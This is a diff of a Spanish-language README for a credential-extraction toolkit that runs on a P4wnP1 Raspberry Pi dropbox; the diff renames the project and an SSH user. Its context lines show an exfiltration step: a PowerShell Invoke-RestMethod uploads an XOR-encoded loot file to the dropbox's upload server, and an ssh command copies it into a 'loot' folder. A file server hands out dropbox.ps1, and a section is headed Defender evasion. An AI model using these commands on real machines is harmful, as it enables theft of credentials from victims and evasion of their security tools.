@@ -1,4 +1,4 @@
-# lazarus-kit
+# zorua-kit
 
 Toolkit de extracción de credenciales para el dropbox P4wnP1 (Raspberry Pi Zero 2W). Uso autorizado: laboratorio, equipos propios, OSCP, CTF.
 
@@ -61,7 +61,7 @@ for ($i = 0; $i -lt $raw.Length; $i++) { $enc[$i] = $raw[$i] -bxor $key[$i % $ke
 Invoke-RestMethod -Uri "http://172.16.0.1:8080/upload" -Method Post -InFile "svcdata.bin" -ContentType "application/octet-stream" -Headers @{"X-Filename"="svcdata.bin"}
 
 # Mover en la Pi
-ssh doro@172.16.0.1 "cp /tmp/uploads/svcdata.bin /home/doro/loot/svcdata.bin"
+ssh zorua@172.16.0.1 "cp /tmp/uploads/svcdata.bin /home/zorua/loot/svcdata.bin"
 ```
 
 ## Evasión de Defender
@@ -78,7 +78,7 @@ ssh doro@172.16.0.1 "cp /tmp/uploads/svcdata.bin /home/doro/loot/svcdata.bin"
 
 - **Upload server**: `http://172.16.0.1:8080/upload` (POST, header `X-Filename`)
 - **File server**: `http://172.16.0.1:8081/` (sirve dropbox.ps1 y binarios)
-- **SSH**: `doro@172.16.0.1` (key auth roto, usar HTTP)
+- **SSH**: `zorua@172.16.0.1` (key auth puede fallar, usar HTTP)
 - **Servicios systemd**: `loot-upload.service`, `loot-fileserver.service` (Restart=always)
 
 ## Pendiente (2026-12-03)
